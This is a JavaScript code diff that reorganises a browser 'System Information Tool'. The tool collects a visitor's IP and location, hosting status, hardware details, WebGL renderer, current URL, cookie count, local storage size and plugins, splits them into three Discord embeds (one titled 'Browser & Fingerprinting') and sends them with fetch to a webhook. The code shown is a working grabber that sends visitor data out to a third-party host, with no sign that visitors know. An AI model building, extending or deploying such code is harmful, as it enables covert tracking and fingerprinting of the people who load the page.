@@ -567,9 +567,12 @@
             }
 
             try {
-                const embed = {
-                    title: "🖥️ System Information Report",
-                    description: "System information gathered for educational purposes",
+                // Create multiple embeds to avoid Discord's 25 field limit
+                const embeds = [];
+
+                // Embed 1: IP and Location Info
+                embeds.push({
+                    title: "🌐 IP & Location Information",
                     color: 0x667eea,
                     fields: [
                         {
@@ -642,7 +645,19 @@
                             value: systemInfo.ipDetails?.hosting !== undefined ? 
                                 (systemInfo.ipDetails.hosting ? "Yes" : "No") : "Unknown",
                             inline: true
-                        },
+                        }
+                    ],
+                    footer: {
+                        text: "System Information Tool - Part 1/3"
+                    },
+                    timestamp: new Date().toISOString()
+                });
+
+                // Embed 2: System Information
+                embeds.push({
+                    title: "💻 System Information",
+                    color: 0x00ff00,
+                    fields: [
                         {
                             name: "💻 Platform",
                             value: systemInfo.platform || "Unknown",
@@ -664,16 +679,6 @@
                             inline: true
                         },
                         {
-                            name: "🌍 Timezone",
-                            value: systemInfo.timezone || "Unknown",
-                            inline: true
-                        },
-                        {
-                            name: "🔗 Current URL",
-                            value: systemInfo.url || "Unknown",
-                            inline: false
-                        },
-                        {
                             name: "📊 Hardware Cores",
                             value: systemInfo.hardwareConcurrency ? `${systemInfo.hardwareConcurrency} cores` : "Unknown",
                             inline: true
@@ -684,37 +689,19 @@
                             inline: true
                         },
                         {
-                            name: "🍪 Cookies Enabled",
-                            value: systemInfo.cookieEnabled ? "Yes" : "No",
+                            name: "🧠 Memory",
+                            value: systemInfo.memoryInfo ? 
+                                `${systemInfo.memoryInfo}GB` : "Unknown",
                             inline: true
                         },
                         {
-                            name: "🕒 Timestamp",
-                            value: systemInfo.timestamp || "Unknown",
-                            inline: false
-                        },
-                        {
-                            name: "💾 Local Storage",
-                            value: systemInfo.storageInfo?.localStorageSize ? 
-                                `${systemInfo.storageInfo.localStorageSize} bytes` : "Unknown",
+                            name: "📐 Pixel Ratio",
+                            value: systemInfo.devicePixelRatio || "Unknown",
                             inline: true
                         },
                         {
-                            name: "🍪 Cookies",
-                            value: systemInfo.cookiesInfo?.cookieCount ? 
-                                `${systemInfo.cookiesInfo.cookieCount} cookies` : "Unknown",
-                            inline: true
-                        },
-                        {
-                            name: "🔌 Plugins",
-                            value: systemInfo.pluginsInfo?.length ? 
-                                `${systemInfo.pluginsInfo.length} plugins` : "0",
-                            inline: true
-                        },
-                        {
-                            name: "🎮 WebGL Renderer",
-                            value: typeof systemInfo.webglInfo === 'object' ? 
-                                systemInfo.webglInfo.renderer || "Unknown" : systemInfo.webglInfo,
+                            name: "📍 Screen Orientation",
+                            value: systemInfo.orientation || "Unknown",
                             inline: true
                         },
                         {
@@ -732,14 +719,49 @@
                             inline: true
                         },
                         {
-                            name: "🧠 Memory",
-                            value: systemInfo.memoryInfo ? 
-                                `${systemInfo.memoryInfo}GB` : "Unknown",
+                            name: "🎮 WebGL Renderer",
+                            value: typeof systemInfo.webglInfo === 'object' ? 
+                                systemInfo.webglInfo.renderer || "Unknown" : systemInfo.webglInfo,
+                            inline: false
+                        }
+                    ],
+                    footer: {
+                        text: "System Information Tool - Part 2/3"
+                    },
+                    timestamp: new Date().toISOString()
+                });
+
+                // Embed 3: Browser & Fingerprinting
+                embeds.push({
+                    title: "🔍 Browser & Fingerprinting",
+                    color: 0xff6600,
+                    fields: [
+                        {
+                            name: "🔗 Current URL",
+                            value: systemInfo.url || "Unknown",
+                            inline: false
+                        },
+                        {
+                            name: "🍪 Cookies Enabled",
+                            value: systemInfo.cookieEnabled ? "Yes" : "No",
                             inline: true
                         },
                         {
-                            name: "📐 Pixel Ratio",
-                            value: systemInfo.devicePixelRatio || "Unknown",
+                            name: "🍪 Cookies Count",
+                            value: systemInfo.cookiesInfo?.cookieCount ? 
+                                `${systemInfo.cookiesInfo.cookieCount} cookies` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "💾 Local Storage",
+                            value: systemInfo.storageInfo?.localStorageSize ? 
+                                `${systemInfo.storageInfo.localStorageSize} bytes` : "Unknown",
+                            inline: true
+                        },
+                        {
+                            name: "🔌 Plugins",
+                            value: systemInfo.pluginsInfo?.length ? 
+                                `${systemInfo.pluginsInfo.length} plugins` : "0",
                             inline: true
                         },
                         {
@@ -754,19 +776,19 @@
                             inline: true
                         },
                         {
-                            name: "📍 Screen Orientation",
-                            value: systemInfo.orientation || "Unknown",
-                            inline: true
+                            name: "🕒 Timestamp",
+                            value: systemInfo.timestamp || "Unknown",
+                            inline: false
                         }
                     ],
                     footer: {
-                        text: "System Information Tool"
+                        text: "System Information Tool - Part 3/3"
                     },
                     timestamp: new Date().toISOString()
-                };
+                });
 
                 const payload = {
-                    embeds: [embed]
+                    embeds: embeds
                 };
 
                 const response = await fetch(webhookUrl, {
